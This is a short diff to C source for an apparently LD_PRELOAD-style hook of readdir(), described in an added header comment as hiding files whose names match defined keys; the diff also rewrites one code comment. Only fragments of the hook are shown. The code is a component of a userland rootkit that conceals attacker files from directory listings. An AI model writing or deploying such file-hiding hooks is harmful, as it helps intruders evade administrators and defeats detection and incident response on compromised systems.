@@ -1,3 +1,10 @@
+/*
+ * Desc: hooks in readdir() to hide files (look into KEYS defined below)
+ *
+ * Author: s1ck
+ *
+ */
+
 #include <dirent.h>
 #include <string.h>
 #include <dlfcn.h>
@@ -21,7 +28,7 @@ struct dirent *readdir(DIR *dirp){
 		    !strstr(dir->d_name,KEY2) &&
 	            !strstr(dir->d_name,KEY3))
 		    break;
-		// basically is we get a match, we continue (IG)
+		// basically if we get a match, we continue else break and return
 	}
 
 	return dir;
